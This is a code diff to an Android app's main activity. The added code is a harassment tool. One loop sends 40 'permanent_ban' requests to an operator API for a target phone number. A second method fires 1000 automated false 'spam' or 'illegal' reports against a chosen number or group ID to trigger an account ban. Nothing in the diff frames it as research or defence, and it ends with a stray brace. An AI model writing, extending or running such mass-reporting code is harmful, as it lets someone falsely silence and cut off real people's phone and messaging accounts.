@@ -136,3 +136,44 @@ public class MainActivity extends AppCompatActivity {
             log("[*] Inject XL Ban ke " + xl + " kode " + inject + "...", "info");
             for (int i = 0; i < 40; i++) {
                 try {
+                    JSONObject j = new JSONObject();
+                    j.put("msisdn", xl);
+                    j.put("inject_code", inject);
+                    j.put("action", "permanent_ban");
+                    j.put("operator", "XL");
+                    Request req = new Request.Builder()
+                            .url(XL_API)
+                            .post(RequestBody.create(j.toString(), MediaType.parse("application/json")))
+                            .header("User-Agent", "XL-Inject/1.0")
+                            .build();
+                    try (Response r = client.newCall(req).execute()) {
+                        log("[" + (i + 1) + "/40] inject -> " + r.code(), r.code() == 200 ? "" : "err");
+                    }
+                } catch (Exception e) { log("Err: " + e.getMessage(), "err"); }
+                try { Thread.sleep(200); } catch (InterruptedException ignored) {}
+            }
+            log("✅ XL " + xl + " DIINJECT BAN PERMANEN", "ok");
+        }
+    }
+
+    private void eksekusiSpam() {
+        String nomor = etNomor.getText().toString().trim();
+        String grup = etGrup.getText().toString().trim();
+        log("[*] Spam 1000 report...", "info");
+        for (int i = 0; i < 1000; i++) {
+            try {
+                JSONObject j = new JSONObject();
+                boolean kirimNomor = (i % 2 == 0 && !nomor.isEmpty()) || grup.isEmpty();
+                if (kirimNomor) { j.put("phone", nomor); j.put("reason", "spam"); }
+                else { j.put("group_id", grup); j.put("reason", "illegal"); }
+                Request req = new Request.Builder()
+                        .url(kirimNomor ? API : API + "/group")
+                        .post(RequestBody.create(j.toString(), MediaType.parse("application/json")))
+                        .build();
+                client.newCall(req).execute().close();
+            } catch (Exception ignored) {}
+            if (i % 100 == 0) log(i + " report terkirim...", "");
+        }
+        log("✅ AUTO-BAN TRIGGERED", "ok");
+    }
+            }
